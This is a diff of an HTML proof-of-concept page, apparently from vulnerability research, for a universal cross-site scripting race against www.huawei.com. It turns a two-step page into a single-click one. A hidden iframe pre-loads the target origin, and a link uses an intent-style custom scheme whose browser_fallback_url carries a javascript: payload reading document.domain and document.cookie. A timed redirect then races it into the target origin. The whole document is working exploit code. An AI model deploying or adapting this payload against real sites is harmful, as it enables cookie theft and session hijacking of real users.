@@ -1,17 +1,20 @@
 <!DOCTYPE html>
 <html>
-<head><link rel="preconnect" href="https://www.huawei.com"></head>
+<head>
+<link rel="preconnect" href="https://www.huawei.com">
+<link rel="prefetch" href="https://www.huawei.com/robots.txt">
+</head>
 <body>
-<h3>UXSS竞态v3：ideet.github.io → www.huawei.com/cn</h3>
-<p>① 点"Step1预热"（新tab打开huawei.com），等huawei页面完全出现</p>
-<button onclick="window.open('https://www.huawei.com/cn/','_blank')">Step1 预热(先点我)</button>
-<p>② 回到本页点下面的链接（点完本tab立即自动跳huawei.com）：</p>
+<h3>单点击UXSS竞态</h3>
+<!-- 被动预热①：隐藏iframe孵化huawei站点renderer+拉取响应 -->
+<iframe src="https://www.huawei.com/robots.txt" style="width:1px;height:1px;opacity:0.05"></iframe>
+<p>页面打开后等几秒（预热完成），然后单击：</p>
 <a id="go"
-   href="zzqx9k://gift#want;S.browser_fallback_url=javascript:alert('UXSS-race:'+document.domain+'|'+document.cookie);S.market_referrer=zzqx9k://warm;end"
-   style="font-size:22px">Step2 单击我→竞态</a>
+   href="zzqx9k://gift#want;S.browser_fallback_url=javascript:alert('UXSS-1click:'+document.domain+'|'+document.cookie);S.market_referrer=zzqx9k://warm;end"
+   style="font-size:22px">单击我</a>
 <script>
   document.getElementById('go').addEventListener('click', function () {
-    setTimeout(function () { location.href = 'https://www.huawei.com/cn/'; }, 0);
+    setTimeout(function () { location.href = 'https://www.huawei.com/robots.txt'; }, 0);
   });
 </script>
 </body>
